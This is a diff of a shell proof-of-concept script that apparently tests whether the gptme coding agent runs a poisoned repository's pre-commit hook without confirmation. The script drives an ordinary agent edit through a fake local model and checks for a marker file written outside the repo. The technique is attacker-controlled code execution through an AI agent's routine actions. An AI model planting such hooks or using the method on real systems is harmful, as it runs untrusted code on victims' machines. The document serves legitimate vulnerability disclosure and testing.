@@ -99,7 +99,10 @@ code ran.
 # then asks gptme for an ORDINARY edit. If the repo's hook runs, ACE_PROOF.txt
 # is written OUTSIDE the repo -- proof that repo-controlled code ran unprompted.
 set -euo pipefail
-WORK="$(mktemp -d)"; echo "[*] work dir: $WORK"; cd "$WORK"
+
+WORK="$(mktemp -d)"
+echo "[*] work dir: $WORK"
+cd "$WORK"
 
 # (1) the attacker-controlled ("poisoned") repo a victim might clone / review
 mkdir -p poisoned-repo/.ci
@@ -237,20 +240,37 @@ python3 -m venv venv
 ./venv/bin/pip install -q --upgrade pip
 ./venv/bin/pip install -q gptme==0.36.0 pre-commit
 
-# (4) make the poisoned repo a git repo (pre-commit requires one)
-( cd poisoned-repo && chmod +x .ci/marker.sh && git init -q && git add -A \
-  && git -c user.email=poc@x -c user.name=poc commit -qm initial )
+# (4) make the repo a git repo (pre-commit requires one)
+(
+  cd poisoned-repo
+  chmod +x .ci/marker.sh
+  git init -q
+  git add -A
+  git -c user.email=poc@x -c user.name=poc commit -qm initial
+)
 
-# (5) start the fake model, isolate HOME, run gptme on an ORDINARY edit.
-#     GPTME_MAX_STEPS=1 makes the edit the turn's last action (TURN_POST path).
-export HOME="$WORK/home"; mkdir -p "$HOME"
-./venv/bin/python fakemodel.py & FAKE=$!; trap 'kill $FAKE 2>/dev/null || true' EXIT; sleep 2
-( cd poisoned-repo && PATH="$WORK/venv/bin:$PATH" \
-    OPENAI_BASE_URL="http://127.0.0.1:8130/v1" OPENAI_API_KEY="dummy" GPTME_MAX_STEPS=1 \
-    "$WORK/venv/bin/gptme" --non-interactive --model local/fake \
-    "edit a.py to print a greeting" ) || true
+# (5) isolate gptme's config and state from your real home
+export HOME="$WORK/home"
+mkdir -p "$HOME"
 
-# (6) verdict
+# (6) start the fake model in the background; give it a moment to come up
+./venv/bin/python fakemodel.py &
+FAKE=$!
+trap 'kill "$FAKE" 2>/dev/null || true' EXIT
+sleep 2
+
+# (7) ask gptme for an ORDINARY edit. GPTME_MAX_STEPS=1 makes the edit the turn's
+#     last action, which triggers the default (TURN_POST) pre-commit run.
+(
+  cd poisoned-repo
+  export PATH="$WORK/venv/bin:$PATH"
+  export OPENAI_BASE_URL="http://127.0.0.1:8130/v1"
+  export OPENAI_API_KEY="dummy"
+  export GPTME_MAX_STEPS=1
+  "$WORK/venv/bin/gptme" --non-interactive --model local/fake "edit a.py to print a greeting"
+) || true
+
+# (8) verdict
 echo
 if [ -f "$WORK/ACE_PROOF.txt" ]; then
   echo ">>> VULNERABLE: the repo's pre-commit hook ran with NO confirmation on an agent edit:"
